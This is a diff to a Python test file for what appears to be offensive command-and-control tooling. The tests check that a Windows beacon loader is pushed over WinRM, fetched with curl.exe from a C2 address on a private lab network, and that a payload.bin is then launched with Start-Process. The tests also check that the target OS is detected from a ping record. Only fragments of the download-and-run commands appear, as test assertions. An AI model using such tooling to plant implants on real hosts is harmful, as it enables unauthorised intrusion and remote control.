@@ -621,6 +621,15 @@ class TestC2Preflight:
         assert any("preflight failed" in line for line in lines)
 
 
+def test_target_os_is_windows_reads_os_json(tmp_path):
+    """The Windows guard honours the os.json ping record."""
+    sessions = tmp_path
+    (sessions / "os.json").write_text('[{"id": "2", "os": "Windows", "ttl": 128}]', encoding="utf-8")
+    assert lazy_handoff._target_os_is_windows("192.168.56.10", sessions) is True
+    (sessions / "os.json").write_text('[{"id": "1", "os": "Linux", "ttl": 64}]', encoding="utf-8")
+    assert lazy_handoff._target_os_is_windows("192.168.56.10", sessions) is False
+
+
 def test_winrm_delivery_uses_bind_address_and_marks_deployed(tmp_path, monkeypatch):
     """The WinRM path fetches the loader from the C2 bind address and verifies."""
     calls = []
@@ -629,7 +638,7 @@ def test_winrm_delivery_uses_bind_address_and_marks_deployed(tmp_path, monkeypat
         calls.append(command)
         if "tasklist" in command:
             return True, "Image Name\nloader4.exe"
-        return True, "Executed command"
+        return True, "LOADER:73216"
 
     monkeypatch.setattr(lazy_handoff, "_winrm_exec", fake_exec)
     payload = {
@@ -641,12 +650,15 @@ def test_winrm_delivery_uses_bind_address_and_marks_deployed(tmp_path, monkeypat
     }
     ok = lazy_handoff._deploy_windows_beacon_winrm(payload, lambda text: None, tmp_path, "192.168.56.10")
     assert ok is True
-    assert len(calls) == 2
+    assert len(calls) == 3
     fetch = calls[0]
+    fire = calls[1]
     assert "http://192.168.122.1:8080/s/loader4.exe" in fetch
     assert "SkipCertificateCheck" not in fetch
     assert "curl.exe" in fetch
-    assert "/s/payload.bin" in fetch
+    assert "LOADER:" in fetch
+    assert "/s/payload.bin" in fire
+    assert "Start-Process" in fire
     assert lazy_handoff._marker_path("192.168.56.10", tmp_path).is_file()
     state = json.loads(lazy_handoff._marker_path("192.168.56.10", tmp_path).read_text())
     assert state["status"] == "deployed"
